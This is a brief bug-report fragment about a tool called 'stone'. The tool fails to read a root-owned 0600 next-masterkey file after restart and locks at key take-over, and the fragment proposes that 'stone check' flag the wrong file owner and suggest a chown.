 - Reproduction: sudo cp a 0600 next file into the instance home and stone restart: the log says 'The source of the next MasterKey could not be read', stone check reports it OK, the stone locks at the take-over.
 - To close it: stone check flags a masterkey.next not owned by $(id -u), with the chown to-do
